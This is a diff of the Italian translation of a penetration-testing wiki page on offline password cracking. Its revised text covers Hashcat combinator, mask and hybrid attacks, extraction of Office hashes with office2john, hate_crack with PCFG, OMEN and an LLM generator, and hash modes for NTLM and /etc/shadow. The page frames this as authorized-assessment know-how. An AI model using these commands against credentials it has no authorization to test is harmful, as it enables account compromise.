 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### Attacchi combinatori guidati da grammatica (esempio di Office cifrato)
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Attacchi combinatori basati sulla grammatica (esempio con un documento Office cifrato)
 
-Una password può essere lunga e contenere diverse classi di caratteri, ma avere comunque uno **spazio di ricerca effettivo** ridotto se segue una grammatica nota. Per un documento Office cifrato ottenuto durante una valutazione autorizzata, `office2john.py` estrae il record di verifica della password; questo consente di effettuare tentativi in locale senza blocchi online, limitazioni della frequenza o MFA. Non aggira la cifratura del documento.<sup>[[2]](#references)[[5]](#references)</sup>
+Una password può essere lunga e contenere diverse classi di caratteri, ma avere comunque uno **spazio di ricerca effettivo** ridotto se segue una grammatica nota. Per un documento Office cifrato ottenuto durante una valutazione autorizzata, `office2john.py` estrae il record di verifica della password; questo consente di effettuare tentativi in locale, senza blocchi, limitazioni della frequenza o MFA online. Non aggira la cifratura del documento.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Rimuovi il campo del nome file aggiunto da John, così che Hashcat riceva solo il verifier:<sup>[[2]](#references)</sup>
+Rimuovete il campo del nome file che John antepone, così che Hashcat riceva solo il verificatore:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Seleziona `-m` in base al prefisso estratto, non all’estensione del file. Hashcat associa `$office$*2007*`, `$office$*2010*` e `$office$*2013*` alle modalità `9400`, `9500` e `9600`; i record legacy `$oldoffice$0/$1` e `$oldoffice$3/$4` usano rispettivamente le modalità `9700` e `9800`.<sup>[[3]](#references)</sup>
+Seleziona `-m` dal prefisso estratto, non dall’estensione del file. Hashcat associa `$office$*2007*`, `$office$*2010*` e `$office$*2013*` alle modalità `9400`, `9500` e `9600`; i record legacy `$oldoffice$0/$1` e `$oldoffice$3/$4` usano rispettivamente le modalità `9700` e `9800`.<sup>[[3]](#references)</sup>
 
-Se le informazioni ricavate dal riutilizzo delle password, dalle policy, dagli indizi o da persone che conoscono l’utente rivelano una grammatica come `<word><number><optional !><word>`, prepara come dizionario sinistro il prefisso enumerabile in modo indipendente. Questo esempio verifica i numeri da `0` a `99`; sostituisci l’intervallo e le trasformazioni con elementi emersi dalla valutazione.<sup>[[5]](#references)</sup>
+Se le informazioni sul riutilizzo delle password, sulle policy, sui suggerimenti o su persone che conoscono l’utente rivelano una struttura grammaticale come `<word><number><optional !><word>`, materializza il prefisso enumerabile in modo indipendente come dizionario sinistro. Questo esempio verifica i numeri da `0` a `99`; sostituisci l’intervallo e le trasformazioni con elementi emersi dalla valutazione.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-La modalità di attacco `1` di Hashcat aggiunge ogni riga del dizionario destro a ogni riga del dizionario sinistro, quindi i file contenenti rispettivamente `L` e `R` righe generano `L × R` candidati prima dell’applicazione di eventuali regole. Il comando seguente è specifico per un record legacy `$oldoffice$3/$4`; cambia la modalità per altri formati Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+La modalità di attacco `1` di Hashcat aggiunge ogni riga del dizionario destro a ogni riga del dizionario sinistro; i file contenenti rispettivamente `L` e `R` righe producono `L × R` candidati prima di applicare qualsiasi regola. Il comando seguente è specifico per un record legacy `$oldoffice$3/$4`; modifica la modalità per gli altri formati Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Questo schema di pre-elaborazione si applica anche ad altri formati verificabili offline: enumerare solo le varianti plausibili di maiuscole/minuscole, date, separatori, cifre o punteggiatura per un componente, quindi combinarlo con il componente rimanente invece di eseguire un brute-force sulla lunghezza nominale completa.<sup>[[4]](#references)[[5]](#references)</sup>
+Questo schema di preelaborazione si applica anche ad altri formati verificabili offline: enumera solo le maiuscole e minuscole, le date, i separatori, le cifre o la punteggiatura plausibili per un componente, quindi combinalo con il componente restante invece di forzare a bruteforce l’intera lunghezza nominale.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Mask attack** (`-a 3`)
+- **Attacco a maschera** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -918,17 +918,17 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt -1 ?d?s ?u?l?l?l?l?l?l?l?1
 hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 ```
 
-#### Convalida i file `.hcmask` prima dell'esecuzione
+#### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Convalida i file `.hcmask` prima di eseguire un attacco
 
-Una riga malformata può passare inosservata tra maschere valide, quindi convalida l'intero file e il keyspace stimato prima di avviare l'attacco. HashcatRosetta indica la riga non valida e restituisce uno stato diverso da zero se una qualsiasi maschera non è valida, rendendo il controllo adatto a script o CI.<sup>[[6]](#references)[[9]](#references)</sup>
+Una riga malformata può passare inosservata tra maschere valide; convalida quindi l’intero file e lo spazio delle chiavi stimato prima di avviare l’attacco. HashcatRosetta segnala la riga non valida e restituisce un codice di stato diverso da zero se una qualsiasi maschera non è valida, rendendo il controllo adatto a script o pipeline CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Non normalizzare i file mask con parser generici CSV o di testo. Hashcat supporta i charset personalizzati `?1` fino a `?8`, tratta `#` come commento solo quando è il primo byte e rimuove gli escape con backslash in un solo passaggio prima di interpretare i token `?`. Pertanto, gli spazi iniziali prima di `#` fanno parte dei dati della mask e l’escaping può cambiare se una sequenza viene interpretata come carattere letterale o come token di charset.<sup>[[6]](#references)[[9]](#references)</sup>
+Non normalizzare i file delle maschere con parser generici per CSV o testo. Hashcat supporta i set di caratteri personalizzati da `?1` a `?8`, interpreta `#` come commento solo quando è il primo byte e rimuove le sequenze di escape con barra rovesciata in un solo passaggio, prima di interpretare i token `?`. Pertanto, gli spazi iniziali prima di `#` fanno parte dei dati della maschera e le sequenze di escape possono determinare se una sequenza è un carattere letterale o un token di set di caratteri.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Attacco Wordlist + Mask (`-a 6`) / Mask + Wordlist (`-a 7`)
+- Attacco Dizionario + maschera (`-a 6`) / Maschera + dizionario (`-a 7`)
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### Passaggi di Hashcat addestrati sul target con hate_crack
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Passate Hashcat addestrate sul bersaglio con hate_crack
 
-[hate_crack](https://github.com/trustedsec/hate_crack) coordina le esecuzioni locali di Hashcat dopo che hai un file di hash e conosci la modalità Hashcat da usare. Hashcat deve essere installato separatamente. Clona il repository includendo i submodule, esegui `make`, quindi avvia una sessione interattiva; la modalità di esempio `1000` corrisponde a NTLM e non è un valore predefinito universale. Nei cloni esistenti, esegui `git submodule update --init --recursive` prima di usare le opzioni PCFG e PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack) orchestra passate Hashcat locali dopo che hai un file di hash e conosci la relativa modalità Hashcat. Hashcat deve essere installato separatamente. Clona il repository con i submodule, esegui `make`, quindi avvia una sessione interattiva; la modalità d’esempio `1000` è NTLM, non un valore predefinito universale. I cloni esistenti devono eseguire `git submodule update --init --recursive` prima di usare le opzioni PCFG e PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Apprendi una grammatica dai testi in chiaro recuperati.** Esegui un passaggio iniziale con dizionario e regole, poi addestra `pcfg_cracker` usando testi in chiaro pertinenti al target. Imposta `pcfgRuleset` in `config.json` sul ruleset addestrato e scegli PCFG (menu `20`) per inviare a Hashcat strutture probabili in streaming, oppure PRINCE-LING (`21`) per creare una lista base PRINCE guidata dalla grammatica. Limita i due generatori con `pcfgMaxCandidates` e `pcfgPrinceLingMaxCandidates`; hate_crack non addestra la grammatica al posto tuo. PCFG apprende la probabilità di strutture come parola base seguita da cifre e simboli, a differenza della grammatica fissa nell'[esempio di combinator guidato da grammatica](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Impara una struttura grammaticale dai testi in chiaro recuperati.** Esegui una passata iniziale con dizionario e regole, quindi addestra `pcfg_cracker` sui testi in chiaro pertinenti al bersaglio. Imposta `pcfgRuleset` in `config.json` sul ruleset addestrato e scegli PCFG (voce di menu `20`) per inviare a Hashcat strutture probabili in streaming, oppure PRINCE-LING (`21`) per creare una lista base PRINCE guidata dalla grammatica. Limita i due generatori con `pcfgMaxCandidates` e `pcfgPrinceLingMaxCandidates`; hate_crack non addestra la grammatica al posto tuo. PCFG apprende la probabilità di strutture come parola base seguita da cifre e simboli, a differenza della grammatica fissa dell’[esempio con combinatore](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Deriva rules a ritroso dalle password note.** Spoonman (menu `22`) prende un corpus in chiaro, compreso il file `.out` non vuoto della sessione corrente, e ricava basewords in minuscolo e rules di Hashcat che ricostruiscono le password osservate. Classifica le rules in base al numero di password del corpus che riproducono. Inizia dal livello con copertura del 50% più alta e amplia solo se il keyspace aggiuntivo è giustificato; combina i basewords derivati con altre wordlist pertinenti quando la copertura è limitata dallo stem mancante, anziché dalla mutazione. Hashcat accetta al massimo 31 funzioni per rule e il suo alfabeto di posizioni copre solo gli indici da `0` a `35`; Spoonman usa un baseword letterale e una rule no-op quando una password non può essere codificata. Corpus molto grandi possono raggiungere il limite del contatore a memoria limitata, quindi fai riferimento alla copertura riportata invece di presumere una ricostruzione completa. Consulta [Hashcat rule behavior](#explain-and-profile-rule-files) prima di riutilizzare l'output in modo indipendente.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Ricava regole a ritroso dalle password note.** Spoonman (menu `22`) prende un corpus in testo semplice, compreso il file `.out` non vuoto della sessione corrente, e ricava parole base composte da lettere minuscole e regole Hashcat che ricostruiscono le password osservate. Ordina le regole in base al numero di password del corpus che riproducono. Inizia dal livello che copre il 50% delle password e amplialo solo se l’aumento dello spazio delle chiavi è giustificato; combina le parole base ricavate con altri dizionari pertinenti quando la copertura è limitata dalla parola radice mancante, non dalla mutazione. Hashcat accetta al massimo 31 funzioni per regola e il suo alfabeto di posizioni raggiunge solo gli indici `0`–`35`; quando una password non è codificabile, Spoonman usa una parola base letterale e una regola no-op. I corpus molto grandi possono raggiungere il limite del contatore a memoria limitata, quindi controlla la copertura indicata invece di presumere una ricostruzione completa. Consulta [Comportamento delle regole Hashcat](#explain-and-profile-rule-files) prima di riutilizzare l’output autonomamente.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Scegli un generatore in base alle prove disponibili.** OMEN (`13`) addestra un modello di transizione tra caratteri a partire da una password list ed enumera i candidati in ordine di probabilità, fino al limite impostato da `omenMaxCandidates`. Il Markov brute force (`15`) può invece creare una tabella `.hcstat2` a partire dalle password crackate nel file `.out` corrente o da una lista selezionata, quindi testare un intervallo incrementale di lunghezze. Quando le informazioni sul target consistono in prosa anziché in password, N-gram (`16`) passa un corpus, anche in formato gzip, a `ngramX.bin`; la dimensione predefinita dei gruppi è tre. Sono alternative, non tre copie della stessa lista di candidati.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Scegli un generatore in base alle prove disponibili.** OMEN (`13`) addestra un modello di transizione tra caratteri a partire da un elenco di password ed elenca i candidati in ordine di probabilità, fino al limite di `omenMaxCandidates`. Il brute force Markov (`15`) può invece creare una tabella `.hcstat2` a partire dalle password recuperate nel file `.out` corrente o da un elenco selezionato e provare un intervallo incrementale di lunghezze. Quando le informazioni sul bersaglio sono in forma di testo anziché di password, N-gram (`16`) passa un corpus, anche in formato gzip, a `ngramX.bin`; la dimensione predefinita del gruppo è tre. Sono alternative, non tre copie dello stesso elenco di candidati.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Espandi solo pool piccoli e plausibili.** Permutation (`17`) riordina ogni carattere di ciascuna parola in input, quindi anche una sola parola di otto caratteri produce `8!` ordinamenti. Combipow (`19`) genera combinazioni di sottoinsiemi non vuoti da un pool breve di parole usate come passphrase; `-s` inserisce spazi e lo strumento rifiuta più di 63 righe in input. Combinator (`6`) può unire più wordlist con separatori tramite `--sepFill`; la concatenazione normale di due liste è gestita dal [native Hashcat combinator](#hashcat-attacks) qui sopra.<sup>[[13]](#references)[[14]](#references)</sup>
+**Espandi solo insiemi piccoli e plausibili.** Permutation (`17`) riordina tutti i caratteri di ogni parola di input, quindi anche una sola parola di otto caratteri produce `8!` ordinamenti. Combipow (`19`) genera combinazioni non vuote di sottoinsiemi da un piccolo insieme di parole per passphrase; `-s` inserisce spazi e lo strumento rifiuta più di 63 righe di input. Combinator (`6`) può unire più dizionari con separatori tramite `--sepFill`; la concatenazione ordinaria di due dizionari è gestita dal [combinator nativo di Hashcat](#hashcat-attacks) qui sopra.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Pianifica gli attacchi iterativi.** Fingerprint (`5`) espande iterativamente le password appena crackate usando frammenti di lunghezza crescente, invece di riespandere l'intero corpus a ogni passaggio; la soglia di keyspace delle combinazioni salta un passaggio `-a 1` troppo grande. Hybrid (`7`) prova decorazioni `?s?d` meno costose prima di mask di prepend/append `?a` più ampie, con `hcatHybridMaxRuntime` che limita la durata dell'esecuzione. Questo è importante perché il costo di un passaggio hybrid è pari alla dimensione della wordlist moltiplicata per lo spazio delle mask, quindi una mask ampia su una lista grande può superare di molto il costo dei passaggi iniziali.<sup>[[13]](#references)[[14]](#references)</sup>
+**Gestisci il budget degli attacchi iterativi.** Fingerprint (`5`) espande iterativamente le password appena recuperate usando frammenti di lunghezza crescente, anziché riespandere l’intero corpus a ogni ciclo; la soglia dello spazio delle chiavi delle combinazioni salta un passaggio `-a 1` troppo oneroso. Hybrid (`7`) prova decorazioni più economiche `?s?d` prima di maschere più ampie con prefisso/suffisso `?a`, mentre `hcatHybridMaxRuntime` limita la durata dell’esecuzione. È importante perché il costo di un passaggio ibrido è pari alla dimensione del dizionario moltiplicata per lo spazio della maschera: una maschera ampia applicata a un dizionario grande può superare di molto i passaggi iniziali.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Genera candidati dalle password recuperate con un LLM locale.** Dopo che un passaggio iniziale ha prodotto un `<hashfile>.out` non vuoto, l'attacco LLM di hate_crack (menu principale `12`, sottomenu **Cracked passwords** `3`) può dedurre basewords specifici per il target, anni, suffissi e uso delle maiuscole, quindi inviare nuovi candidati a Hashcat. I corpus piccoli possono includere le password in chiaro recuperate nel prompt del modello; quelli più grandi vengono invece riassunti in statistiche. Questo approccio generalizza le convenzioni osservate, invece di limitarsi a riproporre le [rules](#explain-and-profile-rule-files) o le [masks](#hashcat-attacks) fisse descritte sopra.<sup>[[13]](#references)[[14]](#references)</sup>
+**Genera candidati dalle password recuperate con un LLM locale.** Dopo che un passaggio iniziale ha prodotto un `<hashfile>.out` non vuoto, l’attacco LLM di hate_crack (menu principale `12`, sottomenu **password recuperate** `3`) può dedurre parole base specifiche del bersaglio, anni, suffissi e maiuscole/minuscole, quindi inviare nuovi candidati a Hashcat. I corpus piccoli possono includere nel prompt del modello i testi in chiaro recuperati; quelli più grandi vengono invece riassunti in statistiche. In questo modo si generalizzano le convenzioni osservate, invece di limitarsi a riproporre le [regole](#explain-and-profile-rule-files) o le [maschere](#hashcat-attacks) predefinite qui sopra.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Configura in `.env` di hate_crack un modello Ollama locale già disponibile; il modello non viene scaricato automaticamente. `OLLAMA_NO_CLOUD=true` rifiuta i modelli contrassegnati come cloud e gli indirizzi di endpoint esterni. Un endpoint localhost da solo non basta: Ollama può inoltrare a un servizio remoto le richieste dirette a un modello `-cloud` e i prompt possono contenere password in chiaro recuperate o statistiche del corpus. Questa impostazione consente comunque endpoint su reti private e non può escludere un proxy di trasporto, quindi verifica il percorso di inferenza prima di inviare dati dei clienti.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Configura in `.env` di hate_crack un modello Ollama locale già servito; il modello non viene scaricato automaticamente. `OLLAMA_NO_CLOUD=true` rifiuta i modelli contrassegnati come cloud e gli indirizzi di endpoint esterni. Un endpoint localhost da solo non basta: Ollama può inoltrare a un servizio remoto un modello `-cloud` e i prompt possono contenere testi in chiaro recuperati o statistiche del corpus. Questa impostazione consente comunque endpoint sulla rete privata e non può escludere un proxy di trasporto; verifica quindi il percorso di inferenza prima di inviare dati dei clienti.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,15 +983,15 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-Confronta la resa dei candidati con passate più economiche basate su regole, maschere e addestramento sul target prima di allocare un budget maggiore. Il modello genera tentativi; Hashcat continua a testarli sugli hash.<sup>[[13]](#references)[[14]](#references)</sup>
+Confronta il rendimento dei candidati con quello dei passaggi più economici basati su regole, maschere e addestramento sul bersaglio prima di assegnare un budget maggiore. Il modello genera tentativi; Hashcat li verifica comunque rispetto agli hash.<sup>[[13]](#references)[[14]](#references)</sup>
 
-#### Modalità Hashcat
+#### <span class="translation-source-anchor" id="hashcat-modes"></span>Modalità di Hashcat
 
 ```bash
 hashcat --example-hashes | grep -B1 -A2 "NTLM"
 ```
 
-Cracking degli hash Linux - file /etc/shadow
+Craccare gli hash Linux: file /etc/shadow
 
 ```
  500 | md5crypt $1$, MD5(Unix)                          | Operating-Systems
@@ -1000,14 +1000,14 @@ Cracking degli hash Linux - file /etc/shadow
 1800 | sha512crypt $6$, SHA512(Unix)                    | Operating-Systems
 ```
 
-Cracking gli hash di Windows
+Craccare gli hash Windows
 
 ```
 3000 | LM                                               | Operating-Systems
 1000 | NTLM                                             | Operating-Systems
 ```
 
-Cracking gli hash delle applicazioni più comuni
+Craccare gli hash delle applicazioni più comuni
 
 ```
   900 | MD4                                              | Raw Hash
@@ -1023,21 +1023,21 @@ Cracking gli hash delle applicazioni più comuni
 
 ## <span class="translation-source-anchor" id="references"></span>Riferimenti
 
-- [1] [Dentro GoBruteforcer: impostazioni predefinite dei server generate dall'IA, password deboli e campagne incentrate sulle criptovalute](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
-- [2] [John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
-- [3] [Hashcat: hash di esempio e modalità Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
-- [4] [Attacco combinator di Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
-- [5] [Pianificazione successoria delle credenziali](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
+- [1] [Dentro GoBruteforcer: impostazioni predefinite dei server generate dall'IA, password deboli e campagne incentrate sulla crittografia](https://research.checkpoint.com/2026/inside-gobruteforcer-ai-generated-server-defaults-weak-passwords-and-crypto-focused-campaigns/)
+- [2] [Strumento John the Ripper: `office2john.py`](https://github.com/openwall/john/blob/bleeding-jumbo/run/office2john.py)
+- [3] [Hash di esempio di Hashcat e modalità per Microsoft Office](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [4] [Attacco combinatore di Hashcat](https://hashcat.net/wiki/doku.php?id=combinator_attack)
+- [5] [Pianificazione della gestione delle credenziali](https://pentestpartners.com/security-blog/estate-planning-of-credentials)
 - [6] [Repository HashcatRosetta](https://github.com/bandrel/HashcatRosetta)
-- [7] [Implementazione del file di debug di Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
-- [8] [Guida alla riga di comando di Hashcat](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
-- [9] [HashcatRosetta: leggere la Stele di Rosetta del password cracking](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
-- [10] [Repository PCFG Cracker e istruzioni per l'uso](https://github.com/lakiw/pcfg_cracker)
-- [11] [Repository OMEN e guida per l'utente](https://github.com/RUB-SysSec/OMEN)
+- [7] [Implementazione dei file di debug di Hashcat](https://github.com/hashcat/hashcat/blob/master/src/debugfile.c)
+- [8] [Guida della riga di comando di Hashcat](https://github.com/hashcat/hashcat/blob/master/docs/hashcat-help.md)
+- [9] [HashcatRosetta: leggere la stele di Rosetta del cracking delle password](https://trustedsec.com/blog/hashcatrosetta-reading-the-rosetta-stone-of-password-cracking)
+- [10] [Repository e utilizzo di PCFG Cracker](https://github.com/lakiw/pcfg_cracker)
+- [11] [Repository e guida per l'utente di OMEN](https://github.com/RUB-SysSec/OMEN)
 - [12] [Issue originale di Spoonman e progettazione della derivazione delle regole](https://github.com/trustedsec/hate_crack/issues/169)
 - [13] [Repository hate_crack e documentazione degli attacchi](https://github.com/trustedsec/hate_crack)
-- [14] [Novità in hate_crack dalla versione 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
-- [15] [Policy delle destinazioni LLM di hate_crack](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
-- [16] [Istruzioni per l'uso di bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
+- [14] [Novità di hate_crack dalla versione 2.0](https://trustedsec.com/blog/whats-new-in-hate-crack-since-2-0)
+- [15] [Policy di hate_crack per le destinazioni LLM](https://github.com/trustedsec/hate_crack/blob/main/hate_crack/llm.py)
+- [16] [Utilizzo di bkcrack](https://github.com/kimci86/bkcrack/blob/master/readme.md)
 - [17] [Tutorial di bkcrack sull'attacco con testo in chiaro noto](https://github.com/kimci86/bkcrack/blob/master/example/tutorial.md)
 {{#include ../banners/hacktricks-training.md}}
